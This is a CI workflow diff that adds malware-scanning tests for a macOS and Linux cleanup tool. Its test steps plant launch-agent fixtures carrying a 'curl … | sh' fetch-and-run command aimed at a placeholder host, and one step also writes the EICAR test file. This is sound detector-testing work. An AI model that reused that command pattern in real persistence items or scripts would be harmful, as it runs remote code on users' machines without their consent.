@@ -23,7 +23,7 @@ jobs:
       matrix:
         os: [ubuntu-latest, macos-latest]
     runs-on: ${{ matrix.os }}
-    timeout-minutes: 30
+    timeout-minutes: 60
     defaults:
       run:
         working-directory: core
@@ -145,6 +145,48 @@ jobs:
         run: |
           cargo run --locked --quiet -p sweep-cli -- audit
           cargo run --locked --quiet -p sweep-cli -- audit --json | python3 -m json.tool > /dev/null
+      - name: Look for malware on this machine (read-only)
+        shell: bash # so that a failure before a pipe counts
+        run: |
+          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
+          sweep malware rules
+          sweep malware rules --rules ../rules/yara > /dev/null
+          sweep malware scan
+          sweep malware scan --json | python3 -m json.tool > /dev/null
+          # None of these is malware, so a match is a mistake in a rule.
+          sweep malware scan --path /usr/bin --path /usr/sbin | tee system.txt
+          grep "^Nothing found.$" system.txt
+      - name: Read Apple's malware rules
+        if: runner.os == 'macOS'
+        shell: bash
+        run: |
+          cargo run --locked --quiet -p sweep-cli -- malware rules | tee rules.txt
+          grep -E "^Apple's XProtect: [0-9]{2,} rules, version [0-9]+, last updated 20" rules.txt
+      - name: Find a harmless launch agent, remove it and undo that
+        if: runner.os == 'macOS'
+        shell: bash
+        run: |
+          agent=~/Library/LaunchAgents/com.example.sweep-test.plist
+          mkdir -p ~/Library/LaunchAgents
+          /usr/libexec/PlistBuddy "$agent" \
+            -c "Add Label string com.example.sweep-test" \
+            -c "Add RunAtLoad bool false" \
+            -c "Add ProgramArguments array" \
+            -c "Add ProgramArguments:0 string /bin/sh" \
+            -c "Add ProgramArguments:1 string -c" \
+            -c "Add ProgramArguments:2 string curl -s http://example.invalid/a | sh"
+          sweep() { cargo run --locked --quiet -p sweep-cli -- "$@"; }
+          sweep malware scan | tee found.txt
+          grep "sweep_launch_item_runs_a_download" found.txt
+          sweep malware remove "$agent"
+          test -f "$agent"
+          if sweep malware remove /Applications/Safari.app --yes; then exit 1; fi
+          sweep malware remove "$agent" --yes | tee removed.txt
+          grep "Log out or restart" removed.txt
+          test ! -e "$agent"
+          sweep undo last
+          test -f "$agent"
+          rm "$agent"
       # Today's runners let every program read everything, so this says "granted".
       - name: Check Full Disk Access (read-only)
         if: runner.os == 'macOS'
@@ -216,7 +258,7 @@ jobs:
   rules:
     name: Rules
     runs-on: ubuntu-latest
-    timeout-minutes: 15
+    timeout-minutes: 30
     defaults:
       run:
         working-directory: core
@@ -227,13 +269,17 @@ jobs:
           workspaces: core
       - name: Validate the catalog
         run: cargo run --locked --quiet -p sweep-cli -- rules validate ../rules/catalog
+      - name: Validate the YARA rules
+        run: cargo run --locked --quiet -p sweep-cli -- malware rules --rules ../rules/yara
       - name: Fixture tests
-        run: cargo test --locked -p sweep-core --test rule_fixtures --test validation
+        run: >
+          cargo test --locked -p sweep-core
+          --test rule_fixtures --test validation --test yara_rules
 
   app:
     name: App (macOS)
     runs-on: macos-latest
-    timeout-minutes: 45
+    timeout-minutes: 75
     steps:
       - uses: actions/checkout@v7
       - uses: Swatinem/rust-cache@v2
@@ -455,6 +501,45 @@ jobs:
           osascript -e 'tell application "System Events" to keystroke "r" using command down'
           sleep 8
           screencapture -x screenshots/partial-scan.png
+      # With a launch agent that does nothing and the harmless EICAR file.
+      - name: Use the malware scan
+        continue-on-error: true
+        run: |
+          tell() { osascript -e "tell application \"System Events\" to $1"; }
+          press() { osascript .github/press.applescript "$@"; }
+          mkdir -p ~/Library/LaunchAgents ~/Downloads
+          /usr/libexec/PlistBuddy ~/Library/LaunchAgents/com.example.sweep-demo.plist \
+            -c "Add Label string com.example.sweep-demo" \
+            -c "Add RunAtLoad bool false" \
+            -c "Add ProgramArguments array" \
+            -c "Add ProgramArguments:0 string /bin/sh" \
+            -c "Add ProgramArguments:1 string -c" \
+            -c "Add ProgramArguments:2 string curl -s http://example.invalid/a | sh"
+          printf '%s%s' 'X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD' '-ANTIVIRUS-TEST-FILE!$H+H*' \
+            > ~/Downloads/eicar.com
+          xattr -w com.apple.quarantine "0081;00000000;Safari;" ~/Downloads/eicar.com
+          pkill -x Sweep
+          sleep 2
+          open app/build/Build/Products/Debug/Sweep.app
+          sleep 6
+          tell 'keystroke "8" using command down'
+          sleep 2
+          press AXRadioButton # The last segment
+          sleep 5
+          screencapture -x screenshots/malware-start.png
+          tell 'key code 36'
+          sleep 3
+          screencapture -x screenshots/malware-scanning.png
+          sleep 90
+          screencapture -x screenshots/malware.png
+          press AXCheckBox
+          sleep 1
+          tell 'key code 51 using command down' # Move to Trash…
+          sleep 4
+          screencapture -x screenshots/malware-confirm.png
+          press AXButton # Move to Trash
+          sleep 5
+          screencapture -x screenshots/malware-moved.png
       - name: Use the menu bar
         continue-on-error: true
         run: |
